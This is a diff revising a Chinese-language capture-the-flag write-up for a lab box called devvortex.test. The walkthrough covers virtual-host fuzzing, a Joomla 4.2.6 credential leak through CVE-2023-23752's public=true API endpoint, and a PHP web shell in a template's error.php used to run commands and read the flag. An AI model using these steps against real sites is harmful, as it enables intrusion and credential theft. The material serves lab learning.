@@ -11,7 +11,14 @@
 
 ## 1. 发现开发虚拟主机
 
-先将公开站点映射到目标 IP：
+先直接访问目标 IP 的公开网站，检查 Contact 页面中的业务联系信息：
+
+```bash
+$ curl -sS http://<TARGET>/contact.html | grep -Eo '[[:alnum:]._%+-]+@[[:alnum:].-]+'
+hello@devvortex.test
+```
+
+联系邮箱给出了公司使用的基础域名。将公开站点映射到目标 IP：
 
 ```text
 <TARGET_IP> devvortex.test
@@ -20,13 +27,13 @@
 hosts 文件只负责名称解析。Nginx 可以让多个站点共用同一个 IP 和 TCP 端口，再根据 HTTP 请求中的 `Host` 请求头选择对应的虚拟主机。因此，发现隐藏站点时不需要预先把它写入 hosts 文件；枚举器只需对同一个目标发送不同的 Host 值。
 
 ```bash
-ffuf -ac -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://devvortex.test/ -H 'Host: FUZZ.devvortex.test'
+$ ffuf -ac -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://devvortex.test/ -H 'Host: FUZZ.devvortex.test'
 ```
 
 发现不同响应后，使用目标 IP 和 Host 头确认：
 
 ```bash
-curl -i -H 'Host: dev.devvortex.test' http://<TARGET>/
+$ curl -i -H 'Host: dev.devvortex.test' http://<TARGET>/
 ```
 
 该虚拟主机返回 Joomla 站点。这里的 `dev` 是一个普通子域名标签；一个有意义的子域名足以表达开发环境，不需要额外叠加多级域名。
@@ -36,7 +43,7 @@ curl -i -H 'Host: dev.devvortex.test' http://<TARGET>/
 检查 Joomla 对外提供的版本清单：
 
 ```bash
-curl -sS -H 'Host: dev.devvortex.test' http://<TARGET>/administrator/manifests/files/joomla.xml
+$ curl -sS -H 'Host: dev.devvortex.test' http://<TARGET>/administrator/manifests/files/joomla.xml
 ```
 
 响应中的版本为 **4.2.6**。Joomla 官方公告将 4.0.0 至 4.2.7 列为 CVE-2023-23752 的受影响版本，修复版本为 4.2.8。参见 [Joomla 官方安全公告](https://developer.joomla.org/security-centre/894-20230201-core-improper-access-check-in-webservice-endpoints.html)。
@@ -46,7 +53,7 @@ curl -sS -H 'Host: dev.devvortex.test' http://<TARGET>/administrator/manifests/f
 Joomla 4 提供 Web Services API。检查应用配置端点：
 
 ```bash
-curl -sS -H 'Host: dev.devvortex.test' -H 'Accept: application/vnd.api+json' 'http://<TARGET>/api/index.php/v1/config/application?public=true' | jq '.data[]?.attributes | {user, password, db, host}'
+$ curl -sS -H 'Host: dev.devvortex.test' -H 'Accept: application/vnd.api+json' 'http://<TARGET>/api/index.php/v1/config/application?public=true' | jq -r '.. | objects | to_entries[]? | select(.key == "user" or .key == "password" or .key == "db" or .key == "host") | "\(.key)=\(.value)"'
 ```
 
 `Accept: application/vnd.api+json` 声明客户端希望接收 JSON:API 格式的响应，是内容协商要求，不是访问控制参数。漏洞的关键是 `public=true` 如何影响 Joomla API Router 的访问判断。
@@ -135,7 +142,7 @@ if (isset($_GET['cmd'])) {
 保存后，通过 HTTP 验证执行身份：
 
 ```bash
-curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=id%20-un'
+$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=id%20-un'
 ```
 
 预期输出：
@@ -147,7 +154,7 @@ www-data
 这说明 PHP 代码由 Web 服务执行，当前系统身份为 `www-data`。随后读取 Web Flag：
 
 ```bash
-curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=cat%20/home/www-data/user.txt'
+$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=cat%20/home/www-data/user.txt'
 ```
 
 提交返回的 `TTP{...}` Flag 即可完成本题。
